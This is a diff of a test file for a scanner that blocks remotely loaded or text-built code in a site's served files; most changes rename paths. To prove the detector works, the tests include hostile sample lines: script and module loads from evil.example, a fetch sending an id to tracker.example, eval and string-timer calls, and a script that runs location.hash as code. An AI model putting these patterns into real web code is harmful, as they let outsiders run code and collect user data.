@@ -1,5 +1,5 @@
 // The remote-code policy (issue #70): no module, worker or script from another host, no code made from text, and only
-// allowlisted hosts in the code the site serves (scripts/check_remote_code.mjs). The first test is the CI check over demo/;
+// allowlisted hosts in the code the site serves (scripts/check_remote_code.mjs). The first test is the CI check over packages/app/site/;
 // the others show what each rule catches, including the exact lines that loaded fzstd, Pyodide and clipper-lib from a CDN
 // before #70.
 import { describe, expect, it } from 'vitest';
@@ -7,14 +7,25 @@ import { ALLOWED_HOSTS, definesFunction, scanText, scanTree, servedFiles, stripC
 
 const rules = (file: string, text: string) => scanText(file, text).map((f) => f.rule);
 
-describe('demo/ serves no remote code', () => {
+describe('packages/app/site/ serves no remote code', () => {
   it('has no findings (this is the CI check)', () => {
     const files = servedFiles();
     expect(files).toEqual(
-      expect.arrayContaining(['demo/index.html', 'demo/ng-hook.js', 'demo/zarr.js', 'demo/nd/nd-seg.js', 'demo/sw.js']),
+      expect.arrayContaining([
+        'packages/app/site/index.html',
+        'packages/app/site/ng-hook.js',
+        'packages/app/site/zarr.js',
+        'packages/app/site/sw.js',
+      ]),
     );
-    expect(files).toEqual(expect.arrayContaining(['demo/vendor/fzstd.js', 'demo/vendor/clipper.js', 'demo/vendor/runtime.js']));
-    expect(files.some((f) => f.startsWith('demo/test/'))).toBe(false);
+    expect(files).toEqual(
+      expect.arrayContaining([
+        'packages/app/site/vendor/fzstd.js',
+        'packages/app/site/vendor/geotiff.js',
+        'packages/app/site/vendor/runtime.js',
+      ]),
+    );
+    expect(files.some((f) => f.startsWith('tests/browser/'))).toBe(false);
     expect(scanTree()).toEqual([]);
   });
   it('allows no CDN host', () => {
@@ -24,14 +35,14 @@ describe('demo/ serves no remote code', () => {
 
 describe('the rules', () => {
   it('catch the lines that loaded third-party code from a CDN before #70', () => {
-    expect(rules('demo/zarr.js', "import * as fz from 'https://cdn.jsdelivr.net/npm/fzstd@0.1.1/esm/index.mjs';")).toEqual([
+    expect(rules('packages/app/site/zarr.js', "import * as fz from 'https://cdn.jsdelivr.net/npm/fzstd@0.1.1/esm/index.mjs';")).toEqual([
       'remote module',
       'host not allowed: cdn.jsdelivr.net',
     ]);
-    expect(rules('demo/ng-hook.js', "const PYO = 'https://cdn.jsdelivr.net/pyodide/v314.0.8/full/';")).toEqual([
+    expect(rules('packages/app/site/ng-hook.js', "const PYO = 'https://cdn.jsdelivr.net/pyodide/v314.0.8/full/';")).toEqual([
       'host not allowed: cdn.jsdelivr.net',
     ]);
-    expect(rules('demo/nd/nd-seg.js', "const m = { exports: {} }; new Function('module', 'exports', src)(m, m.exports);")).toEqual([
+    expect(rules('packages/app/site/a.js', "const m = { exports: {} }; new Function('module', 'exports', src)(m, m.exports);")).toEqual([
       'code from text',
     ]);
   });
@@ -46,19 +57,23 @@ describe('the rules', () => {
       "new SharedWorker('//evil.example/s.js');",
     ];
     for (const line of js)
-      expect(rules('demo/a.js', line), line).toContain(
+      expect(rules('packages/app/site/a.js', line), line).toContain(
         line.includes('Worker') ? 'remote worker' : line.includes('importScripts') ? 'remote script' : 'remote module',
       );
-    expect(rules('demo/index.html', '<script type="module" src="https://evil.example/a.js"></script>')).toContain('remote script');
-    expect(rules('demo/index.html', '<link rel="modulepreload" href="//evil.example/a.js">')).toContain('remote stylesheet or module');
-    expect(rules('demo/index.html', '<script type="module">import a from "https://evil.example/a.js";</script>')).toContain(
+    expect(rules('packages/app/site/index.html', '<script type="module" src="https://evil.example/a.js"></script>')).toContain(
+      'remote script',
+    );
+    expect(rules('packages/app/site/index.html', '<link rel="modulepreload" href="//evil.example/a.js">')).toContain(
+      'remote stylesheet or module',
+    );
+    expect(rules('packages/app/site/index.html', '<script type="module">import a from "https://evil.example/a.js";</script>')).toContain(
       'remote module',
     );
   });
   it('catch code made from text', () => {
-    expect(rules('demo/a.js', 'const f = eval(text);')).toEqual(['code from text']);
-    expect(rules('demo/a.js', "setTimeout('run()', 10);")).toEqual(['code from text']);
-    expect(rules('demo/a.js', 'const g = new  Function("return 1");')).toEqual(['code from text']);
+    expect(rules('packages/app/site/a.js', 'const f = eval(text);')).toEqual(['code from text']);
+    expect(rules('packages/app/site/a.js', "setTimeout('run()', 10);")).toEqual(['code from text']);
+    expect(rules('packages/app/site/a.js', 'const g = new  Function("return 1");')).toEqual(['code from text']);
   });
   it('catch code made from text that the first scan let through: window.eval, Function() without new, a timer given a name (#107)', () => {
     const bad = [
@@ -71,12 +86,12 @@ describe('the rules', () => {
       'setInterval(code);',
       'const tick = "tick()"; function tock() {} setTimeout(tick, 10);', // a function of another name does not count
     ];
-    for (const line of bad) expect(rules('demo/a.js', line), line).toEqual(['code from text']);
+    for (const line of bad) expect(rules('packages/app/site/a.js', line), line).toEqual(['code from text']);
     // the same in an inline script of a page
-    expect(rules('demo/index.html', '<script type="module">const s = location.hash.slice(1); setTimeout(s, 0);</script>')).toEqual([
-      'code from text',
-    ]);
-    expect(rules('demo/index.html', '<script>window.eval(name)</script>')).toEqual(['code from text']);
+    expect(
+      rules('packages/app/site/index.html', '<script type="module">const s = location.hash.slice(1); setTimeout(s, 0);</script>'),
+    ).toEqual(['code from text']);
+    expect(rules('packages/app/site/index.html', '<script>window.eval(name)</script>')).toEqual(['code from text']);
   });
   it('allow a timer given a function this file defines, and names that only look like eval or Function', () => {
     const ok = [
@@ -88,13 +103,15 @@ describe('the rules', () => {
       'setTimeout(() => run(), 10); setTimeout(async () => run()); setTimeout(function () {}, 1);',
       'AsyncFunction(1); obj.Function(2); myFunction(3); x.eval(4); evaluate(5); window.evaluate(6);',
     ];
-    for (const line of ok) expect(rules('demo/a.js', line), line).toEqual([]);
+    for (const line of ok) expect(rules('packages/app/site/a.js', line), line).toEqual([]);
     expect(definesFunction('function $go() {}', '$go')).toBe(true);
     expect(definesFunction('const go = "go()"', 'go')).toBe(false);
   });
   it('catch a host that is not allowlisted, or computed, wherever the URL is used', () => {
-    expect(rules('demo/a.js', "fetch('https://tracker.example/pixel?u=' + id);")).toEqual(['host not allowed: tracker.example']);
-    expect(rules('demo/a.js', 'const u = `https://${host}/x`;')).toEqual(['host not allowed: (computed)']);
+    expect(rules('packages/app/site/a.js', "fetch('https://tracker.example/pixel?u=' + id);")).toEqual([
+      'host not allowed: tracker.example',
+    ]);
+    expect(rules('packages/app/site/a.js', 'const u = `https://${host}/x`;')).toEqual(['host not allowed: (computed)']);
   });
   it('allow relative and same-site modules, allowlisted data hosts, look-alike names, and URLs in comments', () => {
     const ok = [
@@ -107,10 +124,10 @@ describe('the rules', () => {
       'const x = retrieval(1); obj.eval(2); const evaluate = 3;',
       'setTimeout(() => run(), 10);',
     ];
-    for (const line of ok) expect(rules('demo/a.js', line), line).toEqual([]);
+    for (const line of ok) expect(rules('packages/app/site/a.js', line), line).toEqual([]);
     expect(
       rules(
-        'demo/index.html',
+        'packages/app/site/index.html',
         '<!-- <script src="https://cdn.example/a.js"></script> --><a href="https://github.com/sensein/allineate">source</a>',
       ),
     ).toEqual([]);
@@ -118,6 +135,6 @@ describe('the rules', () => {
   it('keep line numbers when comments are blanked', () => {
     const text = "// one\n/* two\nthree */\nimport x from 'https://evil.example/x.js';\n";
     expect(stripComments(text).split('\n')).toHaveLength(text.split('\n').length);
-    expect(scanText('demo/a.js', text)[0]).toMatchObject({ line: 4, rule: 'remote module' });
+    expect(scanText('packages/app/site/a.js', text)[0]).toMatchObject({ line: 4, rule: 'remote module' });
   });
 });
